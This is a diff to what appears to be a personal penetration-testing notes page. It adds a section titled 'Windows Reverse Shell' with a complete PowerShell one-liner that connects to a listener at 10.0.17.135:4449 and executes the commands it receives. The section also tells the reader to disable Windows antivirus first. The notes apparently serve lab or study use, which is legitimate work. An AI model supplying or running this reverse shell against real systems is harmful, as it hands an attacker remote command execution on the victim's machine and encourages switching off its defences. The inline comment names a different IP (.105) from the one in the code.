@@ -31,6 +31,15 @@ Using Weevely ([Here's](https://github.com/5huckle/OFFICIALTECHJOURNAL/wiki/Weev
 > ftp -i 10.0.5.25
 
 *** 
+## Windows Reverse Shell
+
+Something that I have come to learn about Windows is that the firewall denies first, asks questions later. To be able to do this one liner, you need to turn off Windows Anti Virus (AV)
+
+### Windows Reverse Shell One Liner (for CMD.exe)
+
+> powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.135',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"\  #  replace the 10.0.17.105 and 4449 with appropriate IP and Port
+
+***
 
 ## Python Reverse Shell
 
